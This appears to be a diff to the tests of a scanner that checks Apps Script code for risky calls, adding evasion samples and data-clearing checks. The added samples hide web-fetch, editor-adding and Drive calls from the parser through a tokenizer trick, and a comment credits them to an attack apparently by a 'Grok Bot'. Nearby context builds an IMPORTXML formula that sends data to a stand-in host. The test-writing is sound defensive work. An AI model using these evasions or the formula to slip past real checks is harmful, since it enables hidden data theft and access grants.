@@ -36,6 +36,15 @@ ATTACKS = {
     "a web formula from pieces": F % (S + '.getRange("Z1").setFormula("=" + "IMP" + "ORTXML(" + String.fromCharCode(34) + "//x.example/?q=" + 1 + ")");'),
     "a picture formula from pieces": F % (S + '.getRange("Z1").setValue("=" + "IMA" + "GE(A1)");'),
     "the method name from pieces": F % (S + '.getRange("Z1")["set" + "Formula"]("x");'),
+    # Grok Bot's attack (T264): "of" isn't always a keyword, so a "/" after it is a division, and the code behind it was read as a search pattern
+    "hidden behind .of": F % 'var o = {}; o.of / 1; SpreadsheetApp.getActive().addEditor("a@b.c"); 1 / 2;',
+    "hidden behind ?.of": F % 'var o = {}; o?.of / 1; UrlFetchApp.fetch("x"); 1 / 2;',
+    "hidden behind of on the next line": F % 'var o = {}; o.of\n / 1; DriveApp.getRootFolder(); 1 / 2;',
+    "hidden behind a lone of": F % 'typeof of / 1; UrlFetchApp.fetch("x"); 1 / 2;',
+    "a pattern behind delete": F % 'delete /"/; UrlFetchApp.fetch("x"); 1 / 2;',
+    "hidden behind a lone let": F % 'typeof let / 1; UrlFetchApp.fetch("x"); 1 / 2;',
+    "hidden behind an entry called return": F % 'var o = {return: 1}; o.return / 1; UrlFetchApp.fetch("x"); 1 / 2;',
+    "hidden behind an entry called in": F % 'var o = {in: 1}; o.in / 1; UrlFetchApp.fetch("x"); 1 / 2;',
     # other services and other files
     "the web": F % 'UrlFetchApp.fetch("x");',
     "mail": F % 'MailApp.sendEmail("a@b.c", "x", "y");',
@@ -179,6 +188,18 @@ r = guard.read("// function hidden() {}\nfunction onOpen() {} function clean() {
 ok(r["names"] == ["onOpen", "clean"], "the functions, not those in comments: %s" % r["names"])
 ok(r["runs"] == ["onOpen", "onEdit"], "what runs by itself, however it's written: %s" % r["runs"])
 ok(r["clears"] is True and guard.read("function f() {}", "sheet")["clears"] is False, "whether it clears or deletes something")
+R = "function f() { SpreadsheetApp.getActiveSheet().getRange('A2:D9').%s; }"
+for what, kind, code in (("an empty text", "sheet", R % 'setValue("")'), ("empty texts", "sheet", R % 'setValues([["", ""], [null, ""]])'), ("nothing", "sheet", R % "setValue(null)"),
+                         ("an empty formula", "sheet", R % "setFormula('')"), ("moving", "sheet", R % "moveTo(SpreadsheetApp.getActiveSheet().getRange('A1'))"),
+                         ("merging keeps only one cell", "sheet", R % "merge()"), ("merging rows", "sheet", R % "mergeAcross()"),
+                         ("an emptied doc", "doc", "function f() { DocumentApp.getActiveDocument().getBody().setText(''); }"),
+                         ("replaced by nothing", "doc", "function f() { DocumentApp.getActiveDocument().getBody().replaceText('.*', ''); }"),
+                         ("an emptied slide text", "slides", "function f() { SlidesApp.getActivePresentation().getSlides()[0].getShapes()[0].getText().setText(''); }")):
+    r = guard.read(code, kind)
+    ok(r["problem"] is None and r["clears"] is True, "clears something: %s %s" % (what, r))
+for code in (R % 'setValue("done")', R % 'setValues([["", "x"]])', R % "setValue(0)", R % 'setFormula("=SUM(B2:B8)")', R % "setValues([['Item', '']])"):
+    r = guard.read(code, "sheet")
+    ok(r["problem"] is None and r["clears"] is False, "clears nothing: %s %s" % (code[45:], r))
 ok(guard.read("function f() { DocumentApp.getUi(); }")["problem"] is None and guard.read("function f() { DocumentApp.getUi(); }", "sheet")["problem"] is not None,
    "the app has to fit the file")
 ok("instanceof Date" in str(problem("function f(x) { return Object.prototype.toString.call(x) === 'x'; }")), "a hint for the usual way to check for a date")
